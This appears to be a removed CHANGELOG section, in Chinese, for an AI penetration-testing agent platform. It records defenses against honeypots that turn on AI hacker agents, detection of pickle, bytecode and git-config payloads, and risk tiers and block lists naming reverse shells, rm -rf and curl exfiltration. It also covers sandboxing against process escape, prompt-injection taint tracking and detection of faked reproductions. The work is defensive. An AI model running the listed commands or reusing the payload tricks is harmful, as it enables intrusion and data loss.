-  - **README/文档**：`README.md` 身份指纹表「MCP 身份改名」升级为「MCP 身份可配置」（含 3 个环境变量）、自指纹审计结论由"⚠️ 待改"更新为"✅ 已可配置"；`HTTP_USER_AGENT.md` MCP 行由"本次不改动"更新为"本轮可配置"。版本 v0.3.45（CHANGELOG + desktop/package.json + package-lock.json）。
-
-## [0.3.44] - 2026-12-02
-
-### 新增
-
-- **P0-11 蜜罐画像/动态指纹跨会话持久化**：P0-10 把指纹库升级为"画像库可扩展的动态指纹"，但动态指纹**仅内存（进程内）**——重启即忘，下次会话同一诱饵重放又得从头学习。本轮补全**跨会话持久化**，闭环补全：上次会话"学到的判别规则"本次会话直接生效——同一诱饵跨会话重放，**启动即识破，无需再喂三次**：
-  - **`agent/honeypot_persist.go`**（新）：状态存 `dataDir/honeypot_state.json`（`--data` 目录，与 SQLite stores 同锚点），**原子写**（临时文件 + rename），best-effort（失败不阻断识别）。`InitHoneypotPersistence(dir)` 启动加载（幂等，缺失/损坏文件不阻断）；`rememberHoneypotProfile` 聚合后（锁外）自动写盘。
-  - **画像库可序列化**：`HoneypotProfile` 全基础类型 JSON——整个注册表直接序列化（有界 `profileMax`，加载防恶意文件撑爆）。
-  - **动态指纹确定性重建**：动态指纹的 `Match` 是**闭包不可序列化**，但 `fp-learned-sha` / `fp-learned-name` 两类是**确定性可重建**的（sha 前缀比较 / 文件名比较）——给 `HoneypotFingerprintDef` 加 `Persist` 重建元数据（`HoneypotFingerprintPersist`：kind/prefix/name/文案字段），加载时按 kind 重建闭包再注册，**无需持久化闭包本身**。内置指纹 `Persist=nil`（init 时重新注册，不持久化）。
-  - **`cmd/baize/main.go`**：启动时 `agent.InitHoneypotPersistence(*dataDir)`（`server.New` 前，worker 跑起来前完成加载）。
-  - **测试**（`honeypot_persist_test.go` 5 例全过）：**端到端跨会话**（第一次会话 pickle 毒物投喂 3 次学习动态指纹+保存 → 清空全部内存状态 → 从磁盘加载 → `detectArtifactHoneypot` 同 SHA256 重放**直接识破**（画像层 strong）+ `detectHoneypotFingerprints` 动态 sha/name 指纹**重建命中**）；缺失文件返回 nil；损坏文件返回 error（调用方忽略，不 panic）；原子写无 `.tmp` 残留；`Init` 幂等（重复调用仅首次生效，不改写目录）。vet/build/agent/全包测试零回归。
-  - **设计边界**（如实记录）：持久化文件含**来源域名/文件名**等敏感画像——`data/` 目录属受控存储（与 SQLite 同权限域），无额外加密；写盘在聚合后同步 best-effort（蜜罐命中低频，IO 可忽略）；版本字段 `version` 留升级余地。
-
-## [0.3.43] - 2026-12-02
-
-### 新增
-
-- **P0-10 指纹库升级：画像库可扩展的动态指纹**：P0-6 的 `detectHoneypotFingerprints` 是**硬编码 if 分支**（新增指纹必须改函数体，不可扩展、不可动态调整）。本轮把指纹库升级为**注册表驱动 + 画像学习派生**——指纹从"预定义死规则"变成"运行时从证据学习"的**动态指纹**：
-  - **`agent/honeypot_fingerprint.go`**（新）：**指纹定义注册表**。`HoneypotFingerprintDef`（ID/蜜罐名/分类/置信度 + `Match(data, filename)` 匹配器 + `Describe()` 动态文案）——内置 P0-6 八款指纹从硬编码 if 迁出，注册进注册表（行为不变，全测试零回归基准）；`RegisterFingerprint` / `UnregisterFingerprint` 运行时增删（可扩展——外部插件或画像学习到的动态指纹**无需侵入 detect 函数体**）；`detectHoneypotFingerprints` 改为遍历注册表收集命中（有界 256：内置 8 + 动态学习上限，超限淘汰最旧动态、内置永远保留）。
-  - **`agent/honeypot_dynamic.go`**（新）：**画像学习派生的动态指纹**——把画像库反哺成新判别规则，形成"画像 → 指纹 → 更准判别"的闭环。学习条件保守（防过拟合/误伤）：画像确认 **strong** 且反复出现（`hits>=3`，或 `hits>=2` 且来源 `>=2`——同一诱饵被多次/多来源投喂是确定性蜜罐的证据）。派生两类：
-    - **SHA256 前缀指纹**（`fp-learned-sha:<prefix>`，**strong**，内容级确定性）：诱饵换 URL/路径/任务重放但内容不变（同哈希前缀，前 8 hex=32bit）→ 直接识破；
-    - **文件名模式指纹**（`fp-learned-name:<base>`，**hint**，需组合）：危险后缀（`.pkl`/`.pyc`/`.so`/`.config`/`.c`/`.h`/`.exe`/`.whl` 等）反复出现，文件名即信号（仅 hint 交人工确认，防误伤正常同名文件）。
-  - **`agent/honeypot_profile.go`** 扩展（画像库可扩展）：`HoneypotProfile` 新增 `Name`（最近命中文件名，供文件名模式学习）/ `SHA256Prefix`（学习的确定性前缀）/ `NamePatterns`（学习的文件名模式）/ `SourceDomains`（学习的来源域名，`extractSourceDomain` 从 `curl https://host/...` 提取 host，容忍 curl/wget/git clone 前缀）；`rememberHoneypotProfile` 聚合后触发 `maybeLearnDynamicFingerprints`（学习器读聚合字段回写画像，锁内安全）。
-  - **测试**（`honeypot_fingerprint_test.go` 5 例 + `honeypot_dynamic_test.go` 7 例，共 12 例全过）：注册自定义指纹即命中/注销后不命中/内置不可注销/幂等覆盖/非法定义拒绝/注册表有界（超限淘汰最旧动态、内置保留）；学习阈值（hits=1 不学）/sha 前缀派生 detect 命中 strong/文件名模式派生 detect 命中 hint/学习幂等（多次投喂仅一条）/非危险后缀不学文件名模式（但学 sha）/非 strong 画像不学/来源域名学习（evil.example.com 提取）。vet/build/agent/全包测试零回归。
-  - **设计边界**（如实记录）：动态 sha 前缀指纹是 32bit 前缀（比完整 SHA256 弱，但能抓"同源字节流后段微变"——与 P0-9 结构指纹模式反哺互补）；学习阈值保守（防过拟合）；动态指纹仅内存（进程内），跨会话持久化未做（延续画像库"默认不写盘"原则）。
-
-## [0.3.42] - 2026-12-02
-
-### 新增
-
-- **P0-9 蜜罐资产主动识别启发式（把画像库反哺成主动识破）**：P0-6/P0-7 的识别只在【目标产物】上跑（`guardArtifactConsumption` 先 `lookupTargetArtifact` 命中才进分支），攻击者把诱饵伪装成**非目标产物**（代理 `Write` 写出、工作区既有文件、`cat` 直读）就绕过。本轮打破"目标产物"边界，把画像库反哺成主动识别：
-  - **`agent/honeypot_active.go`**（新）：`activeHoneypotScan` 对**任意被读取的文件**做主动蜜罐识别——字节级指纹扫描（复用 P0-6）+ **指纹模式反哺**（`profileWithFingerprint` 用画像库已记录的指纹 ID 做**跨 SHA256** 匹配：诱饵重新生成字节微变但结构指纹不变，同指纹再次出现即识破，无需精确 SHA256 相等）；
-  - **分级**：画像库已确认（strong 或命中>=2）→ `Known`（可 `deny`）；首次字节命中 → `detected`（`ask`，人工确认）——不误伤正常文件读取；
-  - **路径级 TTL 缓存**（30s，防高频重复扫同文件）+ 单文件 4MiB 上限（复用）+ 有界缓存 4096 项；
-  - **打破目标产物边界**：`artifact_guard.go` 的 `Read` 分支先查目标产物（命中走原有 deny/ask 不变），**未命中才走主动识别**（补"非目标产物"缺口）；`Bash` 分支新增 `bashReadPath`（`cat`/`head`/`tail`/`xxd`/`od`/`strings`/`less`/`more`/`type` 提取文件路径）→ 读取命令也主动扫描；
-  - **测试**（`honeypot_active_test.go`）：8 例全过——非目标产物识破（detected）/指纹模式反哺（跨 SHA256 → Known，画像聚合 Hits>=2）/正常文件不误伤/Read 挂载级（detected→ask、Known→deny）/Bash(cat) 挂载级/缓存一致/bashReadPath 路径提取（跳过 `-l`/`-5` 选项、POSIX 绝对路径不 join）。vet/build/agent/全包测试零回归。
-  - **设计边界**（如实记录）：主动识别只扫文件（目录/过大/无权限返回 nil）；指纹 ID 判定复用 P0-6 固定指纹（不引入动态指纹库）；非目标产物首次命中是 `ask` 而非 `deny`（保护正常文件读取不被误伤）。
-
-## [0.3.41] - 2026-12-02
-
-### 新增
-
-- **P1 架构级沙箱 · 方向 C · M2 沙箱化 Bash 执行通道（万总拍板选 A——自实现 SandboxBash 替换执行通道）**：把 Bash 执行从 norma SDK 内部搬到白泽自己手里，前台执行真正施加进程级隔离（Job Object / 进程组 + 资源限制 + BAIZE_TASK_ID + 超时即杀），后台保留 SDK 语义。这是差距清单 P4「执行环境关联」的完整落地：
-  - **`agent/sandbox_bash.go`**（新）：`NewSandboxBash()` 复刻 SDK `NewBash()` 的 schema/描述/提示/安全地板（catastrophicBash 四类硬 deny），但 `Run` 走沙箱前台：
-    - **前台同步**：自 spawn + 沙箱隔离（`newSandboxProc`，平台特定）+ `BAIZE_TASK_ID` 注入（复用 M0）+ **超时即杀**（fail-closed 收紧——不再"超时转后台继续跑"，转后台=脱离沙箱约束=逃逸窗口）；
-    - **显式后台**：委托 SDK `tc.Tasks`（保持 `TaskOutput`/`TaskStop`/`TaskList` 联动不破坏，后台任务本就 `setDetached`+`treeKill`+50MiB 输出上限隔离）；
-    - **`SandboxedDefaultTools(exclude...)`**（新）：`defaultToolsExcept(exclude+"Bash")` + `NewSandboxBash()`——统一替换入口，Name 保持 `"Bash"`（维持工具选择逻辑、收尾隐藏 `Settlement.DisabledTools["Bash"]`、intentdrift 一致性）。
-  - **`agent/sandbox_bash_windows.go`**（新，`//go:build windows`）：**Job Object 隔离**——`CREATE_SUSPENDED` 创建进程 → `AssignProcessToJobObject` → `ResumeThread` 主线程（进程进入 job 前不执行任何代码，**无逃逸窗口**，比 M2 预研的"运行态 spawn+Assign"严格）；`KILL_ON_JOB_CLOSE` + 进程内存 512MiB + 活动进程 32 + 单进程 CPU 10min；超时/失败 `TerminateJobObject` 杀整树（比 taskkill 可靠）。
-  - **`agent/sandbox_bash_unix.go`**（新，`//go:build !windows`）：进程组隔离（`Setpgid`）+ 树杀（`kill(-pid, SIGKILL)`）。landlock/rlimit 属 M1（需 Linux 真机验证，如实记录不夸大）。
-  - **装配替换**（六处，Bash→SandboxBash）：`worker.go` / `chat.go` / `delegate_child.go` / `mainagent.go` / `planner.go` / `webfetch.go`——所有 agent 的 Bash 前台执行都走沙箱，且均经 `guardPanic` 包上守护壳（P0 蜜罐识别 + M0 注入不受影响）。
-  - **测试**（`sandbox_bash_test.go` + `sandbox_bash_tree_test.go`）：12 例全过——schema/空命令/超时夹取/前台执行/exit code/超时即杀/后台委托/BAIZE_TASK_ID/权限地板/装配替换/挂载级/**孙进程逃逸专项**（主进程在 job 内 spawn 的孙进程在超时后被 job 终止，证明无逃逸窗口）。vet/build/agent/全包测试零回归。
-  - **P1 方案评审**：`docs/白泽-P1架构级沙箱方案评审-2026-12-02.md`（三路径利弊，推荐 C 进程级沙箱先行）。
-
-## [0.3.40] - 2026-12-02
-
-### 新增
-
-- **蜜罐指纹识别（ArtexPot 反制 · P0-6 主动识破）**：把 ArtexPot 七款蜜罐的【字节级结构指纹】反哺成确定性识别启发式，挂在目标产物**下载落地后、消费前**（比 P0-1~P0-5 的"等代理踩雷才拦"更早一步——下载完成即识破，主动识别而非被动拦截）。源码反哺自黑鸟 NebuSec ArtexPot 开源仓库（2026-12-02 指纹分析）：
-  - **`agent/honeypot_detect.go`**（新）：蜜罐指纹识别器，纯字节模式 + 轻量组合信号（不做完整 pickle/marshal 解析，不引入依赖）。指纹映射：
-    - `fp-pickle-exec`（Class 2 pickled-backups）：pickle 魔数 + 拼名原语（`string.ascii_lowercase`+`operator.getitem/add`）+ raw-deflate(-15) → `builtins.exec(zlib.decompress(...))` 调用图；
-    - `fp-pickle-exec-plain`（Class 2，非混淆版）：pickle 魔数 + 明文 exec + zlib.decompress + -15；
-    - `fp-pyc-shadow`（Class 2 shadowed-bytecode）：`__pycache__` 下 PEP552 checked-hash .pyc（flags=0b11）+ 拼名原语；
-    - `fp-repr-eval`（Class 2 stateful-form）：`datetime.__dict__['__builtins__']` + fromhex + decompress(-15)；
-    - `fp-git-danger`（Class 1 unclonable-repository）：`.git/config` 含危险键（复用 P0-3 `dangerousGitKey` 判定）；
-    - `fp-cred-hook`（Class 3 keyless-ops-repository）：`credential_process`/`user.exec`/`ProxyCommand` + `tw-*` bundled helper；
-    - `fp-aux-pycall`（Class 3 billing-sdk）：原生模块含 `aux_pycall` 或 `builtins\0exec\0` 解释器 bugdoor；
-    - `fp-native-ext`（Class 3 unpatched-advisory，hint）：原生扩展源码（`--help` 触发加载器）。
-  - **分级**：`strong`（蜜罐无疑 → deny fail-safe）/ `hint`（需人工确认 → ask）；单文件扫描上限 4 MiB（防 OOM）。
-  - **挂载**：`guardArtifactConsumption` 消费命中前优先扫目标产物指纹（Bash + Read 两路）；命中 strong → `deny` + `markArtifactSuspected` 跨 worker 广播（P0-4 联动）；`assembly.go` 输出蜜罐专用文案（`HoneypotBlockMessage`）。
-  - **跨 worker**：`TargetArtifact.Fingerprints` 字段记录命中指纹 ID，`recordArtifactFingerprints` 写回 + 可疑标记升级。
-  - **P0-6 反制测试基准**（`agent/honeypot_detect_test.go`）：七款蜜罐指纹载荷 13 例全过（含误伤对照、scan 文件级、跨 worker、挂载级 `guardArtifactConsumption`、Call 级端到端 `guardedTool.Call`）——"用他们的指纹验他们的蜜罐"。
-  - 挂载链验证：`guardedTool.Call` 蜜罐指纹 → `res.IsError=true` + 文案含 `fp-pickle-exec`（SDK 阻断语义为 Result 而非 Go err）。
-
-## [0.3.39] - 2026-12-02
-
-### 新增
-
-- **目标产物隔离（ArtexPot 反杀 P0-1~P0-5）**：对照黑鸟 NebuSec《蜜罐反杀 AI 黑客》2026-12-01 实测报告（ArtexPot 七款蜜罐，36 次运行 33 次反控、最快 27s 交出 root），把文章三类失守路径（Class 1 可信工具 0day / Class 2 隐式代码执行 / Class 3 蓄意代码执行）从「模型面」补到「工具运行时面」——白泽原防护（ASI06 围栏/意图漂移/数据流追踪/代次闸门）全在模型面，文章实证提示注入 0/8、命令注入 0/17 全被拦住；但攻击目标是「目标返回的文件字节被解释器/工具运行时消费」，参数是文件路径、不含文本 marker，文本级 taint 不命中。落地：
-  - **P0-1 目标产物字节追踪**（`agent/artifact_ledger.go`）：目标产物注册表（路径→来源→sha256→可疑，原子），`extractDownloadTargets` 解析 curl/wget -o、git clone、pip download 落地路径。
-  - **P0-2 毒物格式消费拦截**（`agent/artifact_guard.go`）：`guardArtifactConsumption` 检测 pickle/joblib/shelve 反序列化、python3 脚本、pip 安装、git checkout/restore/merge/pull、执行二进制、import → 命中目标产物 **deny（fail-safe）**；未命中 **ask**（放行+审计溯源警告，不误伤合法取证）。
-  - **P0-3 Git 配置消毒**（`agent/git_sanitize.go`）：剥离 `.git/config` 危险键（core.fsmonitor/core.sshCommand/core.pager/filter.*/alias.*/submodule.*/diff.*/merge.*），堵住「无法克隆的仓库」27 秒 root 通道。
-  - **P0-4 跨 worker 实时警告**：全局原子注册表天然共享，`markArtifactSuspected` → 所有 worker `lookupTargetArtifact` 即见可疑标记。
-  - **P0-5 反制测试基准**（`agent/artifact_guard_test.go`）：七类载荷 11 例全过——「用他们的枪验我们的盾」。
-  - 挂载点：`assembly.go` `guardedTool.Call`（ASI06 检查后、真正执行前判定，白泽层可自由阻断，不受 P1 架构墙限制）。粒度用户拍板 2026-12-02：目标产物才 deny，其余 ask。
-
-## [0.3.38] - 2026-12-01
-
-### 新增
-
-- **Guard 安全差距落地（P0-P3，对照《Agent 运行时安全》差距清单，只降不升）**：把「执行代次」「四阶段证据」「LOG_ONLY 灰度」「检测器不可用」四条差距从纸面落到运行时——
-  - **P0 执行代次机制**：`engine.Pause` 推进任务代次（`generations` sync.Map + atomic.Uint64），`runIntent` 快照代次注入验证回调，`guard.preToolUse` 代次闸门**拒旧 Worker 副作用**（暂停后迟到的派发不再生效）。
-  - **P1 四阶段证据**：新增 `guard/operation.go` OperationLedger——稳定 `operation_id`（`taskID|tool|sha256(input)[:8]`）+ 状态机 `pending/ok/failed/unknown`，**防盲重试**（`unknown` 不重跑，避免同一高危动作重复执行）。
-  - **P2 LOG_ONLY 灰度**：`intercept_rules.mode`（`enforce`/`log_only`，幂等 ALTER），`handleDeny` 统一 deny 处理（`log_only` 旁路观察），审计记录**降级标记**。
-  - **P3 检测器不可用**：`Interceptor.Healthy()` 检查，A3/A4 在检测器失活时 **fail-safe 拒绝**（非静默放行），堵住「检测器挂了=不设防」。
-  - 新增 13 个测试（P0:3 + P1:5 + P2:1 + P3:2 + 其他），guard 全量绿。P4（执行环境关联）因单进程无沙箱/EDR 事件源、工具在 norma 内部无法注入 taskID 而**挂起**。
-
-### 修复
-
-- **桌面端 Linux 三处自适应**：`resolveBaizeExe` 按 `process.platform` 选 `baize`/`baize.exe`；Linux 资源区只读+无执行位 → 复制到 `userData/bin` 并 `chmod 755`；`chrome-sandbox` 无 setuid → 自动加 `--no-sandbox`；`config.json` 不可写 → 复制 `userData` 作 cwd。
-- **Windows 跨平台静态分析（intercept）**：`expand.ListEnviron` 在 Windows 上把环境变量名大写化（`p=one`→`P=one`），而 bash 变量区分大小写，导致含循环变量的内联脚本（`bash -c "...$p..."`）误判 `unbound variable`、静默降级为「内联执行内容不确定」。新增 `caseSensitiveEnviron`（`caseSensitiveEnv`）替代两处调用（`inlineShellWords`/`constantWordFields`），Windows 与 Linux 行为一致。
-- **sed 路径解析（intercept/static_sed.go）**：两处把 `exec.LookPath` 解析出的可执行路径与硬编码 `/bin/sed`、`/usr/bin/sed`（及 `/bin/cat`、`/usr/bin/cat`）比较，Windows 上返回 `C:\...\sed.exe` 永不相等，导致 `generatedSedSnapshot`/`staticSedPrefixKnown` 判不定。改为按 basename（剥离 `.exe` 扩展名）比较，`nativeInterpreterFile` 仍校验真实 ELF/PE 二进制。
-- **测试跨平台健壮性**：symlink 需管理员/开发者模式 → `t.Skip`（`python_shell_environment_test.go`、`task_files_test.go`）；Windows 保留设备名 `nul` 作文件名 → 改 `nul-bytes`；Windows 反斜杠路径拼进 bash 命令 → `filepath.ToSlash`（`review_context_test.go`、`script_resolution_test.go`）。
-
-## [0.3.35] - 2026-11-29
-
-### 新增
-
-- Baize 桌面端（Electron 套壳，`desktop/`）：把 baize（单 exe = Web 管理界面 + Agent 控制台 + 流量录制代理）套成原生桌面应用——双击图标 → 探测 `http://127.0.0.1:8787/api/health`，已在跑则复用（壳不接管、关壳不停服务），未跑则 spawn 捆绑的 `baize.exe`（`-addr 127.0.0.1:8787` 强制仅本机、`-data %APPDATA%/Baize/data`、`-proxy 127.0.0.1:8788`，cwd 指向 config.json 所在目录以便读数据库配置）→ 轮询就绪（≤15s）→ 原生窗口加载管理界面；窗口全关仅收掉本壳启动的 baize。`desktop/main.js`（主进程）+ `package.json`（electron-builder portable 配置）+ `README.md`；`desktop/logic-test.js` 纯 Node 验证两分支（复用/spawn 就绪）。打包产物 `Baize-Desktop-v0.3.35.exe`（portable 单 exe，内含 baize.exe 资源）。后端零改动。
-- 动作分级与爆炸半径预算（借《AI 渗透测试智能体·被测环境安全》§5）：新增 `guard/action_tier.go` 五级动作风险分级（A0 只读观测 / A1 低影响探测 / A2 有状态写入 / A3 高风险 / A4 禁止），判据由非 LLM 的确定性启发式按「就高不就低、按影响不按意图」计算——A4 硬拦（rm -rf / DROP / mkfs / dd 覆盘 / 反弹 shell / 勒索框架 / find -delete / del /S 等）、A3 提权横向与数据导出验证（sudo / ssh / mysqldump / curl -d@ 文件外传 / chmod 777 等）、A2 写入与单文件删除、A1 探测、A0 兜底；新增 `guard/action_budget.go` 每任务爆炸半径预算（A2≤5、A3≤1、A4 恒 0），`Spend` 原子扣减、耗尽即停、不因重试追加；装配点 `server/manager.go` 的 `taskFromPG` 为每个任务注入默认预算。判定匹配解析出的命令文本而非原始 JSON（`json.Marshal` 会把 `>` 转义成 `\u003e` 令重定向判据落空），易冲突命令名（passwd/crontab/git 等）加前后缀约束防 `/etc/passwd` 一类路径误判；非 shell 工具按工具名分级（Write/Edit→A2、Read/Grep→A0）。
-- 动作指纹死循环检测（§7.2）：新增 `guard/loop_detector.go` + `ActionFingerprint`——hash(目标+动作类型+关键参数)，同一指纹在 60s 窗口内出现 ≥3 次判定循环（仅对 A2+ 高危动作，避免误伤正常只读探测），触发平台熔断拦截；`Guard.tierGate` 在拦截链路统一执行预算扣减与循环检测，独立于 Fence，不论 Fence 是否激活都作用于高危动作。新增 `guard/action_tier_test.go`   覆盖分级/指纹/预算/循环（含就高不就低、窗口过期、负值关闭、nil 兼容）。
-- 群聊 lead 路由（hermes v0.22.7 移植，按房间可选）：`agent/group` 新增 lead 状态机——`routing=="lead"` 且消息未点名任何人时，lead Bot 先做一次路由 turn（`StatusRoute`），判定以 `room.routed` 事件记录（`target_member_id`/`assigned_by`）且**不广播**，被派成员经 `AssignedBy` 直接回应；点名消息（@handle/@all/@everyone）绕过 lead 照常解析；路由失败（无目标）回退 everyone 轮流，绝不死循环。`server/groups_api.go` 的 turn 循环新增 `StatusRoute` 分支执行 lead 判定。新增 `agent/group/lead.go` + `lead_test.go`。
-- 群聊 agent 间互相 @（既有策略 + lead 模式补测）：`unaddressedMemberMentions` 让 Bot 发言里的 `@handle` 拉队友进下一轮（被 @ 且此后未再发言者），prompt 明示可 @ 队友；补 lead 模式下 @ 仍生效的单测。
-- 群聊 peer 跨网关 A2A：新增 `agent/a2a` 包（AgentCard/Message/Part/Task + JSON-RPC 2.0 `task/send` 客户端与服务端，Bearer 认证，同步单端点）；`Target` 增加 `GatewayURL`/`PeerToken`；`runGroupMemberTurn` 对 peer 成员走 A2A 调远端 gateway 执行其本地 Bot；本 gateway 暴露 `POST /a2a` 端点（豁免浏览器 JWT、由 `ARTEX_A2A_TOKEN` 保护）；创建房间 API/前端支持 kind=peer 与 routing/lead。新增 `agent/a2a/a2a_test.go`。
-- Skill 指纹溯源 + 静态安全检测（借强网论坛·中移/启明「无侵入式 Skill 进程级溯源监测和运行隔离」）：在既有 `provenance.json` 树哈希溯源（`SkillTreeHash`/`CheckSkillProvenance`，已隔离篡改/漂移）之上补齐「Skill 安全检测中心」静态维度——`server/skillguard.go` 新增**敏感信息检测**（`skillSecretWarn`：私钥块/AWS·Google·OpenAI·GitHub·Slack 硬编码密钥/凭据赋值/`bearer`，全部 WARN 不阻断，避免误伤含测试常量的合法安全 skill）与**CLI 执行封装提示**（`skillCLIWarn`：正文指令 agent 执行任意 shell/子进程 = 权限过高主因，提示建议沙箱封装）；`PrecheckSkill` 的 Warn 改为**聚合去重+限量**（按规则类×文件去重，最多 4 条+计数，避免 anthropic-cybersecurity 4533 文件大库每加载刷屏）。静态检测结果缓存进 provenance（`ScanVerdict`/`LastScan`：clean=确认安全、warned=已检测待人工确认，`UpdateSkillScanVerdict`/`ProvenanceScanVerdict`），加载时溯源 OK 且已扫描（clean/warned）则跳过重扫——对齐「已确认安全则不进行检测」；重钉/重装自动清空 verdict 触发重扫。新增 `server/skillguard_scan_test.go`（密钥/CLI/干净不误报/缓存往返/重钉清空）。
-- 三阶段链路分析判据（借强网论坛·深盾「基于逻辑漏洞的检出技术原理」）：把 `report_finding` 准入守卫从「一次报告」升级为「候选威胁点→漏洞线索→可信结论」多阶段判据。新增 `db/evidence_chain.go` 纯函数 `ValidateEvidenceChain`（阶段1 攻击面发现：trigger_point 定位候选威胁点；阶段2 链路分析：data_flow source->sink + repro_conditions 前置/权限校验；阶段3 结果验证：**安全控制核查**——此前缺失，检查 evidence/impact 是否提及框架防护/安全封装/WAF/鉴权/参数化等，明确否定词优先）与 `ApplyEvidenceChainGuard`（只降不升：阶段3 未通过且自报 high/critical → 保守降 medium；阶段1/2 缺失仅提示，容忍黑盒/无源码，不硬性拒绝）。接入 `agent/tools.go` 的 `report_finding` 守卫（与既有投机措辞降级、多 CVE 综述拒绝同链路）。新增 `db/evidence_chain_test.go`（完整链/缺结果验证/黑盒容忍/一次性报告/触发点定位/source-sink 变体/保守化）。
-- Swarm 对抗评审（借强网论坛「AI 源生多智能体·Swarm 运行机制」的「验=对抗式评审：用另一个 Agent 质疑结论」）：把 `review-queue` 从「人工批量确认/驳回」升级为「Review Agent 独立复核」。新增 `db/adversarial_review.go` 纯函数 `EvaluateAdversarialReview`（agree→adopt 采纳定性；disagree→retest 打回重验：status 回 pending + evidence_grade 降回 self_claim；inconclusive→hold 保持待复核；只降不升）与 `ApplyAdversarialReview`（单事务内更新状态+重置证据等级，复用 `SetFindingStatusTx` 登记推送）。新增 `server/adversarial_review.go` 两个端点：`POST /api/exploration/findings/{id}/adversarial-review`（提交 Review Agent 质疑结果→判据处置）与 `.../adversarial-review/run`（经可注入 `adversarialExecutor` 复用 A2A/群聊触发独立 Review Agent 质疑，拿到结果后处置；未配置返回 409）；`Server` 增加 `adversarialExecutor` 字段（生产走 peer/group 接线，测试注入 stub）。新增 `db/adversarial_review_test.go` + `server/adversarial_review_test.go`。
-- Swarm 对抗评审·生产接线（补齐上一条的 `adversarialExecutor` 空钩子，让 `/adversarial-review/run` 真正端到端触发 Review Agent）：新增 `db.ParseReviewOutcome`（从 Review Agent 回复解析 verdict，否定/质疑优先——歧义时偏向「打回重验」这一只降不升的安全动作；不可解析→保守视为 inconclusive）+ `server/adversarial_review.go` 的 `reviewAgentPrompt`（标准复核提问：证据链四要素+待定性，要求首行输出 agree/disagree/inconclusive）与 `newAdversarialExecutor`（镜像 `runPeerMemberTurn` 发送侧：`a2a.NewClient`→`SendTask`→取最后文本产物解析 verdict）。`Server.New` 读 `ARTEX_REVIEW_AGENT_GATEWAY/TOKEN/NAME` env，配置则挂真实执行器，未配置保持 nil（`/run` 仍 409）。新增 `TestParseReviewOutcome`（13 用例）+ `TestReviewAgentPrompt` + `TestAdversarialExecutorNilDB`（nil db 守卫不 panic）。
-- Swarm 对抗评审·前端入口（让 `/adversarial-review/run` 可实际操作）：`web/src/lib/types.ts` 新增 `AdversarialOutcome`/`AdversarialDisposition`/`AdversarialReviewResult`；`web/src/lib/api.ts` 新增 `adversarialReviewRun`（发起 Review Agent 质疑）与 `adversarialReview`（人工录入质疑结论）；`web/src/components/review-queue-card.tsx` 在批量确认/驳回旁新增「对抗评审」按钮（紫色），对选中项逐条调 `/run`（proposed=confirmed），聚合展示 outcome→disposition（认可/质疑/无法定论 → 采纳/打回重验/待人工），409（未配置 Review Agent 网关）给出明确提示。
-- 真实生效判定（借鉴强网论坛·中科院软件所 ReproBench：**45.3% 的智能体复现是「模拟替代」**——mock server/C harness/替代目标，输出看起来成功但真实目标从未执行；侯勤胜「调用≠已成功」同源）：新增 `db/simulated_repro.go` 纯函数 `IsSimulatedRepro`（模拟/仿真/替代标记命中、**否定词优先**——「非 mock/未用 mock/真实复现」不判模拟；RE2 中文无 `\b` 词边界、`_simulated` 下划线吞 `\bsimulat`，故中文/`simulat` 模式不用 `\b`）。接入 `ValidateEvidenceChain` 阶段2：repro_conditions 疑似模拟替代 → 即使有 source->sink 路径也不得视为真实复现（Pass 强制 false，交 `ApplyEvidenceChainGuard` 保守降级），堵住「看起来成功」盲区。guard 侧 `real_effect.go` 新增 `IsSimulatedAction`（仅 shell 类工具判定），`tierGate` 对 A2+ 模拟替代动作审计留痕（不阻断——模拟替代不增加破坏半径，只影响结果可信度）。新增 `db/simulated_repro_test.go`（判据 24 例 + 阶段2 集成 + 真实复现不误判）+ `guard/real_effect_test.go`。
-- Skill 密钥置信度分层（借鉴奇安信星图 S&P 2025/2027 密钥泄漏测量：宽泛规则平均 3266:1 噪声、精确率 <0.1%，且**服务端密钥 vs 前端 API key 处置完全不同**——撤销/轮换 vs 收紧额度）：`server/skillguard.go` 的 `skillSecretWarn` 拆分——`skillSecretInfo`（明确低置信·前端公开 key：AIza Google 前端 API key）+ `secretConfidenceLevel`/`contextAround`（对命中的密钥片段取上下文，呈测试/占位/前端特征则降为低置信提示；`example`/`demo` 是英文单词强信号——随机生成的真实密钥不会含，命中即文档示例）。`PrecheckSkill` 正文/脚本密钥循环改为分层：疑似服务端密钥（撤销/轮换）vs 低置信·前端/测试占位（收紧额度），降低对大型安全 skill 示例常量的高置信刷屏。新增 `server/skillguard_confidence_test.go`（判据分层/上下文/集成），并更新既有 `TestPrecheckSecretInBody`/`TestPrecheckSecretInScript` 适配分层语义。
-- ASI06 外部内容隔离·跨调用数据流追踪（补上「静态围栏看不到的那一半」）：`untrusted.go` 的 `<untrusted_external_data>` 围栏只管外部内容本身，看不到**外部内容被后续工具参数引用**这条跨调用数据流。新增 `agent/dataflow.go` 运行时 taint ledger（按 `RunInfo` 隔离，`s:<SessionID>`/`t:<TaskID>/<IntentID>`，有界：32 段×64KB、256 命中）——外部内容工具（WebFetch / mcp__*）返回后 `recordExternalSpans` 把**围栏前原始文本**记入 ledger（marker + 16-rune shingle 指纹预计算）；任何后续工具调用 `checkToolArgTaint` 扫描参数 JSON 字符串叶，命中即数据流：marker 子串（URL/IPv4/域名/路径——模型最常"复制出来再传给工具"的结构化对象）或 ≥2 个不同 16-rune 连续窗口同现（复制了一段正文/命令）。ASI06 响应在 `guardedTool.Call`：A3/A4（提权/横向/外传/破坏）+ 外部数据溯源 → **平台隔离阻断**（不让外部内容直接驱动高危动作）；A0/A1/A2 → 放行但给结果打「ASI06 外部数据溯源」警告（与既有审计留痕不阻断哲学一致）。全部确定性、非 LLM 判定，无 LLM 亦端到端可验。新增 `agent/dataflow_test.go`（runKey/marker 提取/两级检出/嵌套 JSON 走查/跨会话隔离/边界/guardedTool 全链路 A1 放行+警告·A3 阻断/RecentHits）。
